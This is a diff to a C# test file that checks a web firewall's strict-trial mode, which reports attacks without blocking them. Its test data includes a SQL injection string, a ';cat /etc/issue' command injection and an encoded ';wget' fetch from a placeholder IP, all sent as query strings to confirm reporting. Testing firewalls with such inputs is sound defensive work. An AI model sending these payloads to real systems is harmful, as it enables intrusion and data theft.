@@ -250,7 +250,7 @@ public sealed class StrictTrialChecks(Stack stack)
         Assert.Equal(200, await admin.StatusAsync($"https://{name}/other?{Script}"));
         Assert.Equal(403, await admin.StatusAsync($"https://{name}/.env?{Script}"));
 
-        // Visitors can't hide from it.
+        // This browser sends no User-Agent, which must not keep a request out of the reports. Visitors can't hide from them.
         Assert.Equal(200, await admin.StatusAsync($"https://{name}/hidden?{Script}", ("X-Gate-Rules-Off", "941100|,941110|,941160|,941390|")));
 
         var trial = $"{Stack.GateUrl}{host}/strict-trial";
@@ -279,7 +279,8 @@ public sealed class StrictTrialChecks(Stack stack)
         var admin = await stack.AdminAsync();
         var host = await admin.AddHostAsync(name, new() { ["Input.FirewallLevel"] = "StandardTryStrict" });
         await Stack.EventuallyAsync("the site is served", async () => await stack.VisitAsync("american", $"https://{name}/") == 200);
-        string[] attacks = [Script, "q=1%27%20UNION%20SELECT%20password%20FROM%20users--%20", "q=../../../../etc/passwd", "q=;cat%20/etc/passwd"];
+        // Nothing that CrowdSec bans for because of the access log, on every level: not ../, /etc/passwd or jndi, for example.
+        string[] attacks = [Script, "q=1%27%20UNION%20SELECT%20password%20FROM%20users--%20", "q=;cat%20/etc/issue", "q=%3Bwget%20http%3A%2F%2F192.0.2.1%2Fx"];
         for (var i = 0; i < 12; i++)
             Assert.Equal(200, await stack.VisitAsync("american", $"https://{name}/page{i}?{attacks[i % attacks.Length]}"));
         await Stack.EventuallyAsync("all are reported", async () => (await admin.GateAsync($"{host}/strict-trial")).All("tbody tr").Count == 12);
